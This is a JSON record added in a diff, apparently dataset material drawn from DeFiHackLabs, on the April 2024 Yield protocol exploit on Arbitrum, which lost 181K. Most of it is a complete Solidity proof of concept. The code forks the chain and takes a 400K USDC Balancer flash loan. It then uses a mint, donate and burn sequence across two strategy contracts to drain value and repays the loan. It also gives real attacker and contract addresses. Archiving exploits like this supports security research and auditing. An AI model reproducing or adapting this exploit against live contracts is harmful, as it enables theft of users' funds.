@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20240401_yield",
+  "slug": "yield_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Yield",
+  "attack_date": "2024-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:arbiscan.io/address/0x3b4ffd93ce5fcf97e61aa8275ec241c76cc01a47#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"src/test/interface.sol\";\n\n// @KeyInfo - Total Lost : 181K\n// Attacker : https://arbiscan.io/address/0x1abe06f451e2d569b3e9123baf33b51f68878656\n// Attack Contract : https://arbiscan.io/address/0xd775fd7b76424a553e4adce6c2f99be419ce8d41\n// Vulnerable Contract : https://arbiscan.io/address/0x3b4ffd93ce5fcf97e61aa8275ec241c76cc01a47\n// Attack Tx : https://arbiscan.io/tx/0x6caa65b3fc5c8d4c7104574c3a15cd6208f742f9ada7d81ba027b20473137705\n\n// @Info\n// Vulnerable Contract Code : https://arbiscan.io/address/0x3b4ffd93ce5fcf97e61aa8275ec241c76cc01a47#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy :\n// Hacking God : https://medium.com/immunefi/yield-protocol-logic-error-bugfix-review-7b86741e6f50\n\ninterface IYieldStrategy is IERC20 {\n    function mint(\n        address to\n    ) external returns (uint256);\n\n    function burn(\n        address to\n    ) external returns (uint256);\n\n    function mintDivested(\n        address to\n    ) external returns (uint256);\n\n    function burnDivested(\n        address to\n    ) external returns (uint256);\n}\n\ncontract Yield is Test {\n    uint256 blocknumToForkFrom = 206_219_811;\n    IYieldStrategy YieldStrategy_1 = IYieldStrategy(0x7012aF43F8a3c1141Ee4e955CC568Ad2af59C3fa); // pool token\n    IYieldStrategy YieldStrategy_2 = IYieldStrategy(0x3b4FFD93CE5fCf97e61AA8275Ec241C76cC01a47); // strategy token valut\n    IBalancerVault Balancer = IBalancerVault(0xBA12222222228d8Ba445958a75a0704d566BF2C8);\n    IERC20 USDC = IERC20(0xFF970A61A04b1cA14834A43f5dE4533eBDDB5CC8);\n\n    function setUp() public {\n        vm.createSelectFork(\"arbitrum\", blocknumToForkFrom);\n        vm.label(address(YieldStrategy_1), \"YieldStrategy_1\");\n        vm.label(address(YieldStrategy_2), \"YieldStrategy_2\");\n        vm.label(address(Balancer), \"Balancer\");\n        vm.label(address(USDC), \"USDC\");\n    }\n\n    function testExploit() public {\n        // Implement exploit code here\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(USDC);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = 400_000 * 1e6;\n        bytes memory userData = \"\";\n        Balancer.flashLoan(address(this), tokens, amounts, userData);\n\n        // Log balances after exploit\n        emit log_named_decimal_uint(\n            \" Attacker USDC Balance After exploit\", USDC.balanceOf(address(this)), USDC.decimals()\n        );\n    }\n\n    function receiveFlashLoan(\n        address[] calldata tokens,\n        uint256[] calldata amounts,\n        uint256[] calldata fees,\n        bytes calldata userData\n    ) external {\n        USDC.transfer(address(YieldStrategy_1), 308_000 * 1e6);\n        YieldStrategy_1.mintDivested(address(this)); // mint pool token with USDC\n\n        uint256 transferAmount = YieldStrategy_1.balanceOf(address(this)) / 2;\n        YieldStrategy_1.transfer(address(YieldStrategy_2), transferAmount);\n        YieldStrategy_2.mint(address(YieldStrategy_2)); // mint strategy token\n\n        YieldStrategy_1.transfer(address(YieldStrategy_2), YieldStrategy_1.balanceOf(address(this))); // donate pool token to strategy token vault\n        YieldStrategy_2.burn(address(this)); // burn strategy token to get pool token\n\n        YieldStrategy_2.mint(address(YieldStrategy_2)); // recover donated pool token\n        YieldStrategy_2.burn(address(this));\n\n        YieldStrategy_1.transfer(address(YieldStrategy_1), YieldStrategy_1.balanceOf(address(this)));\n        YieldStrategy_1.burnDivested(address(this)); // burn pool token to USDC\n\n        USDC.transfer(address(Balancer), amounts[0]);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-04/Yield_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "181K",
+    "references": [
+      "https://medium.com/immunefi/yield-protocol-logic-error-bugfix-review-7b86741e6f50"
+    ]
+  }
+}
